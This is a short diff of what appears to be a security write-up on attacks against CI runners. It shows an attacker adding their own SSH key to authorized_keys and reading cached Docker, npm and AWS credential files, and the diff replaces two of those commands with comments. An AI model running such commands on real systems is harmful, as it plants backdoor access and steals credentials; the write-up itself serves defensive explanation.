@@ -39,8 +39,8 @@ echo "attacker-public-key" >> ~/.ssh/authorized_keys
 
 # 3. Steal cached credentials from previous jobs
 cat ~/.docker/config.json  # Docker registry credentials
-cat ~/.npmrc               # npm tokens
-cat ~/.aws/credentials     # AWS credentials from previous deployments
+# read the npm token file in the home directory               # npm tokens
+# read the AWS credentials file in the home directory     # AWS credentials from previous deployments
 ```
 
 #### Process Injection
